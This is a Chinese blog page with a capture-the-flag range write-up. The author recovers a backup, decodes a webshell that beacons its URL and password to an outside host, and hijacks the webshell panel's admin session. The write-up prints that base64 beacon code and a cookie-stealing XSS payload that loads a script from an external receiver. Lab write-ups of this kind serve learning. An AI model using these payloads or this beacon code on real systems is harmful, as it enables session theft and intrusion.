@@ -1,0 +1,714 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+  
+<head>
+  <meta charset="utf-8">
+  <meta name="author" content="董沅鑫, yuanxin.me@gmail.com" />
+  
+  
+  
+  <title>分类: ctf | 隐形卟</title>
+
+  <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
+
+  
+    <meta name="keywords" content="笔记,打靶," />
+  
+
+  <script>
+    console.log('\n%c Hexo-theme-bmw v4.0 ' + '%c 🎉 https://github.com/dongyuanxin/theme-bmw 🎉\n' + '\n%c View demo online ' + '%c 🔍 https://godbmw.com/ 🔍  \n' , 'color: #fadfa3; background: #030307; padding:3px 0;', '', 'color: #fadfa3; background: #030307; padding:3px 0;', '');
+  </script>
+
+  
+    <meta name="description" content="日常随笔">
+  
+
+  
+
+  
+    <link rel="icon" href="/images/favicon.ico">
+    <link rel="apple-touch-icon" href="/images/touch-icon.png">
+  
+
+  <link href="https://cdn.bootcss.com/fancybox/3.5.2/jquery.fancybox.min.css" rel="stylesheet">
+  
+<link rel="stylesheet" href="/css/base.css">
+<link rel="stylesheet" href="/icon/iconfont.css">
+<link rel="stylesheet" href="/css/github-markdown.css">
+<link rel="stylesheet" href="/css/highlight.css">
+
+
+  
+<script src="/js/util.js"></script>
+<script src="/js/valine.min.js"></script>
+
+
+  
+
+  
+    <link href="https://cdn.bootcss.com/aplayer/1.10.1/APlayer.min.css" rel="stylesheet">
+    <script src="https://cdn.bootcss.com/aplayer/1.10.1/APlayer.min.js" async></script>
+  
+
+  
+    <link href="https://cdn.bootcss.com/social-share.js/1.0.16/css/share.min.css" rel="stylesheet">
+  
+  
+  <script src="//cdn.bootcss.com/jquery/3.3.1/jquery.min.js" async></script>
+  
+  
+
+<meta name="generator" content="Hexo 8.1.1"></head>
+
+  <body>
+
+    
+
+    <div id="app">
+
+      <div class="header-wrap">
+  <header>
+    <div class="site-brand">
+      <div class="site-title">
+        <a href="/">日常随笔，谁家正经人谁做笔记啊 ！！！</a>
+      </div>
+    </div>
+    <nav class="site-navigation">
+      <ul class="nav-menu">
+      
+        <li class="nav-item" data-path="/">
+          
+            <a 
+              href="/"
+              target="_self"
+            >
+              主页
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/archives/">
+          
+            <a 
+              href="/archives/"
+              target="_self"
+            >
+              归档
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/categories/">
+          
+            <a 
+              href="/categories/"
+              target="_self"
+            >
+              分类
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/tags/">
+          
+            <a 
+              href="/tags/"
+              target="_self"
+            >
+              标签
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/friends/">
+          
+            <a 
+              href="/friends/"
+              target="_self"
+            >
+              友链
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/about/">
+          
+            <a 
+              href="/about/"
+              target="_self"
+            >
+              关于
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="">
+          
+            <a href="javascript:void(0);" v-else>抓到我</a>
+            <ul class="nav-menu--dropdown">
+              
+                <li>
+                  <a 
+                    href="#" 
+                    target="_blank"
+                  >
+                    Github
+                  </a>
+                </li>
+              
+                <li>
+                  <a 
+                    href="#" 
+                    target="_blank"
+                  >
+                    知乎
+                  </a>
+                </li>
+              
+            </ul>
+          
+        </li>
+      
+      </ul>
+    </nav>
+    <i class="iconfont icon-menu"></i>
+  </header>
+</div>
+
+<script>
+  let links = document.querySelectorAll('.nav-item');
+  for(let link of links){
+    let childrenLink = link.querySelector('ul');
+    link.addEventListener('mouseenter', () => {
+      if(childrenLink) {
+        childrenLink.className = "nav-menu--dropdown active";
+      }
+    })
+    link.addEventListener('mouseleave', () => {
+      if(childrenLink) {
+        childrenLink.className = "nav-menu--dropdown";
+      }
+    })
+  }
+  let rootRealPath = getRealPath(window.location.pathname, true);
+  for(let link of links) {
+    let linkPath = link.getAttribute("data-path");
+    if(linkPath && getRealPath(linkPath, true) === rootRealPath) {
+      link.className = "nav-item hover";
+    }
+  }
+
+  let iconMenu = document.querySelector("i.iconfont.icon-menu"),
+    iconMenuClicked = false;
+  let navDOM = document.querySelector("nav.site-navigation");
+  iconMenu.addEventListener("click", () => {
+    iconMenuClicked 
+      ? navDOM.className = "site-navigation active"
+      : navDOM.className = "site-navigation";
+    iconMenuClicked = !iconMenuClicked;
+  })
+</script>
+
+      
+
+
+
+
+
+
+
+
+<div class="container post-index">
+
+  
+
+<div class="post">
+  <h1 class="article-title">
+    <span>一次打靶场记录</span>
+  </h1>
+  <div class="article-top-meta">
+    <span>
+      发布 : 
+      2023-04-13
+    </span>
+    
+      <span>
+        分类 : 
+          <a href="/categories/%E7%AC%94%E8%AE%B0/">
+            笔记
+          </a>
+      </span>
+    
+    
+      <span>
+        浏览 : <span class="article-timer" data-identity="一次打靶场记录"></span>
+      </span>
+    
+  </div>
+
+  
+
+  <div class="article-content">
+    <div class="markdown-body">
+      <p>题目提示</p>
+<p><img src="/images/csdn/130131258/b0dcbc91d10e0399b2dcc161df474002.png" alt="在这里插入图片描述"></p>
+<h2 id="1、目录爆破"><a href="#1、目录爆破" class="headerlink" title="1、目录爆破"></a>1、目录爆破</h2><p>在对靶场进行信息收集、目录扫描之后发现结果存在<a target="_blank" rel="noopener" href="http://www.zip,data.zp/">www.zip,data.zp</a> 两个备份文件<br><img src="/images/csdn/130131258/1b00d37bf69671e8f8e315048ca3d5d1.png" alt="在这里插入图片描述"><br>下载回来解压之后发现<a target="_blank" rel="noopener" href="http://www.zip是网站备份文件,data.zip是数据库文件,存在一个maccms的数据库/">www.zip是网站备份文件，data.zip是数据库文件，存在一个maccms的数据库</a><br>苹果cms的数据库，导入本地数据库。<br><img src="/images/csdn/130131258/b17021cd301236734d8ba0a72ed46bc2.png" alt="在这里插入图片描述"><br>admin表</p>
+<p><img src="/images/csdn/130131258/a2a930bda945444dada0d8a6105bc45e.png" alt="在这里插入图片描述"></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">在mac_admin 管理员表中找到第一个flag: flag&#123;ashndjkd123213&#125;</span><br></pre></td></tr></table></figure>
+
+
+<p>对admin密码进行解，尝试后台登录失败，放弃</p>
+<p><img src="/images/csdn/130131258/4973696506be2610a817ced8022738fb.png" alt="在这里插入图片描述"></p>
+<h2 id="2、网站源码webshell"><a href="#2、网站源码webshell" class="headerlink" title="2、网站源码webshell"></a>2、网站源码webshell</h2><p>根据提示webshell查杀对网站备份<a target="_blank" rel="noopener" href="http://www.zip进行查杀./">www.zip进行查杀。</a><br>使用D盾进行扫描，发现可疑文件</p>
+<p><img src="/images/csdn/130131258/6b7dd9eba2f3effbd126566c7ebc14d8.png" alt="在这里插入图片描述"></p>
+<p>看起来像个大马，关键部分截</p>
+<p><img src="/images/csdn/130131258/7f1c1be931358247610ace6b8d1d9587.png" alt="在这里插入图片描述"></p>
+<p><img src="/images/csdn/130131258/dd7dd1305e4910b43d2a1bad5d370d9f.png" alt="在这里插入图片描述"></p>
+<p>访问对应网站目录php文件，404不存在</p>
+<p><img src="/images/csdn/130131258/d007f86fffe535b5f56e9f116b18f6d9.png" alt="在这里插入图片描述">例如：<br>对webshell进行代码审计，还原部分代码，从php代码中看出这个大马对关键词都进行了编码之类的操作</p>
+<p><img src="/images/csdn/130131258/91da5366b9a5c81a54c8b61cba628f15.png" alt="在这里插入图片描述"><br><img src="/images/csdn/130131258/8cb27694783f4e89f37d2ba912fd541d.png" alt="在这里插入图片描述"></p>
+<p>发现一串base64字符，解码之后得到</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">JHBhc3N3b3JkID0gIk1qRXlNRFkxTURFM01nYWRtaW5oYWNrZXIiOwoka2s9J2ZsYWd7YXNqZGFsa3NkajgzMmpkb2p9JzsKJHU9JF9TRVJWRVJbIkhUVFBfSE9TVCJdLiRfU0VSVkVSWyJQSFBfU0VMRSJdOwokcGhwX3NlbGY9c3Vic3RyKCRfU0VSVkVSWydQSFBfU0VMRiddLHN0cnJwb3MoJF9TRVJWRVJbJ1BIUF9TRUxGJ10sJy8nKSsxKTsKZWNobyAiPHNjcmlwdCBzcmM9J2h0dHA6Ly8xNzMuODIuMTM5LjM2OjMzMzMvYXBpLmFzcD91cmw9aHR0cDovLyR1LyRwaHBfc2VsZiZwYXNzPSRwYXNzd29yZCZpZD0xJz48L3NjcmlwdD4iOw==</span><br></pre></td></tr></table></figure>
+<p><img src="/images/csdn/130131258/645fef5b0663733602b13a649c6397a1.png" alt="在这里插入图片描述"></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">第二个flag到手：flag&#123;asjdalksdj832jdoj&#125;</span><br></pre></td></tr></table></figure>
+
+<h2 id="3、Xss-打cookie"><a href="#3、Xss-打cookie" class="headerlink" title="3、Xss 打cookie"></a>3、Xss 打cookie</h2><p>对解码的关键部分分析：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$password</span> = <span class="string">&quot;MjEyMDY1MDE3Mgadminhacker&quot;</span>;</span><br><span class="line"><span class="variable">$kk</span>=<span class="string">&#x27;flag&#123;asjdalksdj832jdoj&#125;&#x27;</span>;</span><br><span class="line"><span class="variable">$u</span>=<span class="variable">$_SERVER</span>[<span class="string">&quot;HTTP_HOST&quot;</span>].<span class="variable">$_SERVER</span>[<span class="string">&quot;PHP_SELE&quot;</span>];</span><br><span class="line"><span class="variable">$php_self</span>=substr(<span class="variable">$_SERVER</span>[<span class="string">&#x27;PHP_SELF&#x27;</span>],strrpos(<span class="variable">$_SERVER</span>[<span class="string">&#x27;PHP_SELF&#x27;</span>],<span class="string">&#x27;/&#x27;</span>)+1);</span><br><span class="line"><span class="built_in">echo</span> <span class="string">&quot;&lt;script src=&#x27;http://xxx.xxx.xxx.xx:3333/api.asp?url=http://<span class="variable">$u</span>/<span class="variable">$php_self</span>&amp;pass=<span class="variable">$password</span>&amp;id=1&#x27;&gt;&lt;/script&gt;&quot;</span>;</span><br></pre></td></tr></table></figure>
+<p>从这段base64解码结果得到新的url,访问</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">http://xxx.xxx.xxx.xx:3333/api.asp</span><br></pre></td></tr></table></figure>
+<p><img src="/images/csdn/130131258/242ddc828db492e7a205f80bdbe25bfe.png" alt="在这里插入图片描述"></p>
+<p>登录入口，弱口令登录失败</p>
+<p><img src="/images/csdn/130131258/171f5b750c7eebed633f4bb073ab0932.png" alt="在这里插入图片描述"></p>
+<p>大马中插入了这一段，分析发现这段代码是向<a target="_blank" rel="noopener" href="http://xxx.xxx.xxx.xx:3333/api.asp">http://xxx.xxx.xxx.xx:3333/api.asp</a> 发送当前访问的url和password 密码，就是大马路径和访问密码，相关搜索后发现，<a target="_blank" rel="noopener" href="http://xxx.xxx.xxx.xx:3333/api.asp">http://xxx.xxx.xxx.xx:3333/api.asp</a> 是一个“黑吃黑”webshell箱子，可以进行xss盗取cookie<br>反制</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line"></span><br><span class="line"><span class="variable">$password</span> = <span class="string">&quot;MjEyMDY1MDE3Mgadminhacker&quot;</span>;</span><br><span class="line"><span class="variable">$kk</span>=<span class="string">&#x27;flag&#123;asjdalksdj832jdoj&#125;&#x27;</span>;</span><br><span class="line"><span class="variable">$u</span>=<span class="variable">$_SERVER</span>[<span class="string">&quot;HTTP_HOST&quot;</span>].<span class="variable">$_SERVER</span>[<span class="string">&quot;PHP_SELE&quot;</span>];</span><br><span class="line"><span class="variable">$php_self</span>=substr(<span class="variable">$_SERVER</span>[<span class="string">&#x27;PHP_SELF&#x27;</span>],strrpos(<span class="variable">$_SERVER</span>[<span class="string">&#x27;PHP_SELF&#x27;</span>],<span class="string">&#x27;/&#x27;</span>)+1);</span><br><span class="line"><span class="built_in">echo</span> <span class="string">&quot;&lt;script src=&#x27;http://xxx.xxx.xxx.xx:3333/api.asp?url=http://<span class="variable">$u</span>/<span class="variable">$php_self</span>&amp;pass=<span class="variable">$password</span>&amp;id=1&#x27;&gt;&lt;/script&gt;&quot;</span>;</span><br><span class="line"></span><br></pre></td></tr></table></figure>
+<p>使用在线xss 接收cookie</p>
+<p><img src="/images/csdn/130131258/c9ae13717b0ea52969d8b09bc74940de.png" alt="在这里插入图片描述"></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">构造请求url为http://xxx.xxx.xxx.xx:3333/api.asp?url=http://193.82.139.35/index.php&amp;pass=&lt;img src=x onerror=s=createElement(<span class="string">&#x27;script&#x27;</span>);body.appendChild(s);s.src=<span class="string">&#x27;//uj.ci/da&#x27;</span>;&gt;&amp;<span class="built_in">id</span>=1</span><br><span class="line"></span><br></pre></td></tr></table></figure>
+
+<p>等待一会收到触发信息，返回了触发页<a target="_blank" rel="noopener" href="http://xxx.xxx.xxx.xx:3333/admin/Php_list.asp%E7%9A%84Cookie%E4%BF%A1%E6%81%AF">http://xxx.xxx.xxx.xx:3333/admin/Php_list.asp的Cookie信息</a></p>
+<p><img src="/images/csdn/130131258/d26a5e87e07a1a1359f7aa1345a4baef.png" alt="在这里插入图片描述"></p>
+<p>访问替换cookie<br><img src="/images/csdn/130131258/c853cee45ea7073db5fe5ea782c8a07d.png" alt="在这里插入图片描述"></p>
+<p>成功进入后台管理页面</p>
+<p><img src="/images/csdn/130131258/57e5b32d73dbbef3e551db21290c573a.png" alt="在这里插入图片描述"></p>
+<p>ASP信封页面发现第三个fla</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">flag&#123;sadjhdjkdh23j1d&#125;</span><br></pre></td></tr></table></figure>
+<p><img src="/images/csdn/130131258/052fc59163d8558c77f10a072e2eca2c.png" alt="在这里插入图片描述"></p>
+<p>php信封页面访问发送过来的马子<br><img src="/images/csdn/130131258/b53b8d81157350bca724a8caa51e5b5f.png" alt="在这里插入图片描述"></p>
+<p>访问 <a target="_blank" rel="noopener" href="http://xxx.xxx.xxx.xx:1080/vendor/topthink/think-helper/composer.php">http://xxx.xxx.xxx.xx:1080/vendor/topthink/think-helper/composer.php</a>  ，输入密码</p>
+<p><img src="/images/csdn/130131258/ba467e2941db9a7d9938262e68e7fc3f.png" alt="在这里插入图片描述"></p>
+<p>c盘根目录存在flag.txt文件</p>
+<p><img src="/images/csdn/130131258/00d1384006ff4605e800703caed6cf84.png" alt="在这里插入图片描述"><br><img src="/images/csdn/130131258/da035c27105eabc50d55afbcba3304e7.png" alt="在这里插入图片描述"><br>通过type flag.txt得到</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">5qCF5qCPCmZnMmQtM2IzLWRqbHtkd2QtZjRqLTNhMS0yMnYtZXNkfQ==</span><br></pre></td></tr></table></figure>
+<p>进行base64解码得到提示是栅栏加密</p>
+<p><img src="/images/csdn/130131258/c9887e6c33a7ef150fde00ac32addebd.png" alt="在这里插入图片描述"></p>
+<p>进行栅栏解密</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">fg2d-3b3-djl&#123;dwd-f4j-3a1-22v-esd&#125; 栅栏解密得flag&#123;12d-dw2-d23-vbf-34e-jsd-dj3&#125;</span><br><span class="line">第四个flag: flag&#123;12d-dw2-d23-vbf-34e-jsd-dj3&#125;</span><br><span class="line">全部到手</span><br><span class="line"></span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/csdn/130131258/526d81d695f4298b4b0eb920037bc57c.png" alt="在这里插入图片描述"></p>
+
+    </div>
+  </div>
+  
+    <div class="copy-right">
+      <div class="markdown-body">
+        <blockquote>
+        
+        
+          本文作者 : 隐形卟 <br/>
+        
+        原文链接 : <a href="">https://k1y2lik.github.io/2023/04/13/%E4%B8%80%E6%AC%A1%E6%89%93%E9%9D%B6%E5%9C%BA%E8%AE%B0%E5%BD%95/</a><br>
+        版权声明 : 本博客所有文章仅用于学习，禁止用来进行一切非法用途！
+        </blockquote>
+      </div>
+    </div>
+  
+  
+  
+    <div class="social-share"
+  style="margin-top: -2rem"
+  data-wechat-qrcode-title="<p>微信扫一扫</p>"
+  data-wechat-qrcode-helper="<p>微信右上角, 扫一扫分享</p>"
+   data-sites="qzone, qq, weibo, wechat, douban, google, facebook, twitter" 
+  
+>
+  <span style="color: #6b7487; font-size: 1.4rem;">分享到: </span>
+</div>
+<script src="https://cdn.bootcss.com/social-share.js/1.0.16/js/social-share.min.js" async>
+  
+
+  
+
+  <div class="article-footer">
+    <div class="article-meta pull-left">
+      <span>
+        
+          <i class="iconfont icon-06tags"></i>标签: 
+          
+          <span class="span--tag">
+            <a href="/tags/%E6%89%93%E9%9D%B6/">
+              #打靶
+            </a>
+          </span>
+          
+        
+      </span>
+    </div>
+    <div class="article-meta pull-right">
+    </div>
+  </div>
+</div>
+
+
+  <aside id="sidebar">
+    <p id="sidebar-header"></p>
+    <ol id="sidebar-toc"></ol>
+  </aside>
+  <script async>setTimeout(generateToc, 10);</script>
+
+
+  <nav class="post-navigation">
+    
+      <div class="nav-pre">
+        <i class="iconfont icon-prev"></i>
+        上一篇:
+        <a href="/2022/11/26/%E8%AE%B0%20linux%20%E7%B3%BB%E7%BB%9F%E7%BC%96%E8%AF%91%E5%A5%BD%E7%9A%84exp%E6%8F%90%E6%9D%83%E6%8F%90%E7%A4%BA%E6%97%A0gcc/" target="_self">记 linux 系统编译好的exp提权提示无gcc</a>
+      </div>
+    
+    
+      <div class="nav-next">
+        下一篇:
+        <a href="/2023/04/19/fastjson%20%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E4%B9%8Bmysql%20JDBC%20%E5%88%A9%E7%94%A8/" target="_self">fastjson 反序列化之mysql JDBC 利用</a>
+        <i class="iconfont icon-next"></i>
+      </div>
+    
+  </nav>
+
+  
+    <a href="#comment" class="comment-anchor"></a>
+<div class="comment-title"><i class="iconfont icon-footprint"></i> 留下足迹 <i class="iconfont icon-footprint"></i></div>
+<div id="vcomments"></div>
+
+<script defer>
+  if( true ) {
+    let path = getRealPath()
+    new Valine({
+      el: "#vcomments",
+      appId: "",
+      appKey: "",
+      notify: false,
+      verify: false,
+      avatar: "robohash",
+      placeholder: "正确填写邮箱, 才能及时收到回复哦♪(^∇^*)",
+      path
+    });
+  }
+</script>
+   
+
+  
+    <script defer>
+const valineAPI = (() => {
+  try {
+    AV.init("", "");
+  } catch(error) {}
+  const isExist = (identity) => {
+    identity = identity || getRealPath();
+    let query = new AV.Query('Timer');
+    return new Promise((resolve, reject) => {
+      query.equalTo("identity", identity);
+      query.find().then(results => {
+        resolve(results.length > 0);
+      }, error => reject(error));
+    })
+  }
+
+  const _get = (identity) => {
+    let query = null;
+    if(identity && identity instanceof Array){
+      let querys = [];
+      for(let i = 0; i < identity.length; ++i) {
+        querys[i] = new AV.Query('Timer');
+        querys[i].equalTo('identity', identity[i]);
+      }
+      query = AV.Query.or.apply(null ,querys);
+    } else {
+      identity = identity || getRealPath();
+      query = new AV.Query("Timer");
+      query.equalTo("identity", identity);
+    }
+
+    return new Promise((resolve, reject) => {
+      query.find()
+      .then(results => resolve(results))
+      .catch(error => reject(error))
+    })
+  }
+
+  const create = (identity) => {
+    identity = identity || getRealPath();
+    return new Promise((resolve, reject) => {
+      let Todo = AV.Object.extend('Timer');
+      let todo = new Todo();
+      todo.set("times", 1);
+      todo.set("identity", identity);
+      todo.save().then(res => resolve(true), error => reject(error));
+    })
+  }
+
+  const update = (identity) => {
+    identity = identity || getRealPath();
+    return new Promise((resolve, reject) => {
+      let query = new AV.Query('Timer');
+      query.equalTo("identity", identity);
+      query.find().then(todos => {
+        todos.forEach(todo => {
+          todo.set("times", todo.attributes.times + 1);
+        });
+        return AV.Object.saveAll(todos);
+      }).then(todos => resolve(true), error => reject(error));
+    })
+  }
+
+  return {
+    isExist,
+    _get,
+    update,
+    create
+  }
+})()
+
+const calcAndWriteTimes = () => {
+  let isPost = true;
+
+  let timerAllDOM = document.querySelectorAll(".article-timer");
+
+  if(isPost) {
+    let identity = timerAllDOM[0].getAttribute("data-identity");
+    valineAPI.isExist(identity)
+    .then(exist => {
+      if(exist) {
+        return valineAPI.update(identity);
+      }
+      return new Promise(resolve => resolve(true));
+    })
+    .then( succuess => valineAPI._get(identity))
+    .then( result => timerAllDOM[0].innerText = result[0].attributes.times)
+    .catch(error => console.log(error.message))
+    return ;
+  }
+
+  let timerDOMCache = {};
+
+  for(let timerDOM of timerAllDOM) {
+    let identity = timerDOM.getAttribute("data-identity");
+    if(timerDOMCache.hasOwnProperty(identity)){
+      timerDOMCache[identity].dom.push(timerDOM);
+    }else{
+      timerDOMCache[identity] = {
+        dom: [timerDOM],
+        times: undefined
+      };
+    }
+  }
+
+  let identities = Object.keys(timerDOMCache);
+  valineAPI._get(identities).then(results => {
+    for(let result of results) {
+      let {identity, times} = result.attributes;
+      timerDOMCache[identity].times = times;
+      timerDOMCache[identity].dom.map(item => item.innerText = times);
+    }
+    for(let identity of identities) {
+      if(timerDOMCache[identity].times){
+        continue;
+      }
+      timerDOMCache[identity].dom.map(item => item.innerText = 1);
+      valineAPI.create(identity);
+    }
+  }).catch(error => console.log(error.message))
+}
+
+if(true){
+  calcAndWriteTimes();
+}
+</script>
+   
+
+</div>
+
+
+      <footer>
+  <p class="site-info">
+    博客已萌萌哒运行<span id="time-to-now"></span><span class="my-face">(●'◡'●)ﾉ♥</span>
+    <br>
+    
+    <br>
+    
+  </p>
+</footer>
+
+
+
+<script>
+const timeToNowDOM = document.querySelector("#time-to-now");
+const startTimestamp = new Date(2020, 7, 10).getTime();
+
+const updateTimeStr = () => {
+  let offset = parseInt(
+      (new Date().getTime() - startTimestamp) / 1000,
+      10
+    ),
+    day = Math.floor(offset / 86400),
+    hour = Math.floor((offset % 86400) / 3600),
+    minute = Math.floor(((offset % 86400) % 3600) / 60),
+    second = Math.floor(((offset % 86400) % 3600) % 60);
+  timeToNowDOM.innerHTML =
+    day + "天" + hour + "小时" + minute + "分钟" + second + "秒";
+  setTimeout(updateTimeStr, 500);
+}
+
+setTimeout(updateTimeStr, 500);
+</script>
+
+
+      <div class="back-to-top hidden">
+  <span>
+    <i class="iconfont icon-60"></i><span></span>%
+  </span>
+</div>
+
+<script>
+const updateIconToTop = percent => {
+  let dom = document.querySelector(".back-to-top span span");
+  dom.innerText = percent;
+  if(percent < 1) {
+    document.querySelector(".back-to-top").className = "back-to-top hidden";
+  } else {
+    document.querySelector(".back-to-top").className = "back-to-top";
+  }
+}
+
+const handleScoll = () => {
+  let isRunning = false;
+  return () => {
+    if (isRunning) return;
+    isRunning = true;
+    window.requestAnimationFrame(timestamp => {
+      let scrollTop =
+          document.documentElement.scrollTop || document.body.scrollTop,
+        scrollHeight =
+          document.documentElement.scrollHeight ||
+          document.body.scrollHeight,
+        clientHeight =
+          document.documentElement.clientHeight ||
+          document.body.clientHeight;
+      isRunning = false;
+      if (scrollTop <= 1) {
+        updateIconToTop(0);
+        return;
+      }
+      if (scrollTop + clientHeight >= scrollHeight) {
+        updateIconToTop(100);
+      } else {
+        updateIconToTop(parseInt(
+          100 * scrollTop / (scrollHeight - clientHeight),
+          10
+        ));
+      }
+    });
+  };
+}
+
+const backToTop = () => {
+  let scrollTop =
+      document.documentElement.scrollTop || document.body.scrollTop,
+    delay = 10,
+    time = 200;
+  if (scrollTop <= 20) {
+    document.documentElement.scrollTop = 0;
+    document.body.scrollTop = 0;
+    return;
+  }
+  let step = Math.ceil(scrollTop * delay / time);
+  let timer = setInterval(() => {
+    scrollTop =
+      document.documentElement.scrollTop || document.body.scrollTop;
+    if (scrollTop - step <= 0) {
+      document.documentElement.scrollTop = 0;
+      document.body.scrollTop = 0;
+      clearInterval(timer);
+    } else {
+      document.documentElement.scrollTop = scrollTop - step;
+      document.body.scrollTop = scrollTop - step;
+    }
+  }, delay);
+}
+
+document.addEventListener("scroll", handleScoll(), false);
+
+document.querySelector(".back-to-top").addEventListener("click", backToTop, false);
+
+</script>
+
+    </div>
+
+    
+      <script type="text/javascript" src="//cdnjs.cloudflare.com/ajax/libs/mathjax/2.7.5/MathJax.js?config=TeX-MML-AM_CHTML" async></script>
+<script>
+  (() => {
+    const mathjaxConfig = {
+      showProcessingMessages: false, //关闭js加载过程信息
+      messageStyle: "none", //不显示信息
+      jax: ["input/TeX", "output/HTML-CSS"],
+      tex2jax: {
+        inlineMath: [["$", "$"], ["\\(", "\\)"]], //行内公式选择符
+        displayMath: [["$$", "$$"], ["\\[", "\\]"]], //段内公式选择符
+        skipTags: ["script", "noscript", "style", "textarea", "pre", "code", "a"] //避开某些标签
+      },
+      "HTML-CSS": {
+        availableFonts: ["STIX", "TeX"], //可选字体
+        showMathMenu: false //关闭右击菜单显示
+      }
+    }
+
+    let mathjaxInterval = setInterval(() => {
+      if(!window.MathJax){
+        return;
+      }
+      window.MathJax.Hub.Config(mathjaxConfig)
+      window.MathJax.Hub.Queue(["Typeset", MathJax.Hub, document.getElementById('app')])
+
+      clearInterval(mathjaxInterval)
+    }, 10)    
+  })()
+</script>
+    
+
+    <script src="https://cdn.bootcss.com/fancybox/3.5.2/jquery.fancybox.min.js" async></script>
+<script async>
+  let fancyTimer = setInterval(function(){
+    if(!window.$){
+      return;
+    }
+    $(document).ready(function() {
+      $(".post img").each(function () {
+        if($(this).parent().get(0).tagName.toLowerCase() === "a") {
+          return;
+        }
+        // $(this).attr("data-fancybox", "gallery"); // if you add 'data-fancybox', img will display after showed
+        var element = document.createElement("a");
+        $(element).attr("data-fancybox", "gallery");
+        $(element).attr("href", $(this).attr("src"));
+        $(this).wrap(element);
+      });
+      
+      clearInterval(fancyTimer);
+    });
+  }, 10);
+</script>
+
+    
+  </body>
+
+</html>
